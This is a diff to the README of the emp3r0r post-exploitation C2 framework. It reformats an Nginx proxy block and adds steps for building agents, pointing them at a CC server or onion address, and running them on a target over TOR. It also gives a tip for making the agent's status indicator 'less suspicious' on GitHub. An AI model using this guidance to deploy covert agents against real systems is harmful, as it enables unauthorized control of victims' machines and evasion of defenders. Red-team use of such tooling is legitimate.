@@ -87,18 +87,18 @@ agent -------> socks5 ------------------> CDN -----------> Nginx ----------> CC 
 Nginx config:
 
 ```conf
-  location /emp3r0r {
-        proxy_pass http://127.0.0.1:9000/ws;
-        proxy_redirect off;
-        proxy_http_version 1.1;
-        proxy_set_header Upgrade $http_upgrade;
-        proxy_set_header Connection "upgrade";
-        proxy_set_header Host $http_host;
+location /emp3r0r {
+    proxy_pass http://127.0.0.1:9000/ws;
+    proxy_redirect off;
+    proxy_http_version 1.1;
+    proxy_set_header Upgrade $http_upgrade;
+    proxy_set_header Connection "upgrade";
+    proxy_set_header Host $http_host;
 
-        # Show realip
-        proxy_set_header X-Real-IP $remote_addr;
-        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
-    }
+    # Show realip
+    proxy_set_header X-Real-IP $remote_addr;
+    proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+}
 ```
 
 To build CC, just change CC IP to your domain name (eg. cc.example.com)
@@ -113,6 +113,30 @@ To run CC server with CDN support enabled:
 
 ### Direct connection
 
+Under `./core`, run `build.py` like this:
+
+```bash
+❯ ./build.py agent
+CC server address (domain name or ip address): 1.2.3.4
+CC status indicator: https://github.com/path/to/your/indicator
+[!] Generating new certs...
+>> creating serial
+...
+```
+
+`1.2.3.4` should be the actual domain/IP address of your CC server, and it has to be reachable for your agents
+
+indicator is important if you use direct connection, emp3r0r agent will keep the CC connection alive if the indicator tells it to,
+when indicator tells agent that CC is not online, agent stops CC connection entirely, it turns to poll mode, only sends packets to the indicator
+
+so make your indicator less suspicious, for example, you can put a text file containing `emp3r0r` on github
+
 ### TOR
+
+Likewise, build the agent with onion domain name as CC IP
+
+To run agent, you have to run TOR proxy first, I have a [static tor binary](https://github.com/jm33-m0/emp3r0r/tree/master/tor) for you
+
+On your target, run `./agent`, it will automatically use TOR proxy (`socks5://127.0.0.1:9050`)
 
 ### CDN
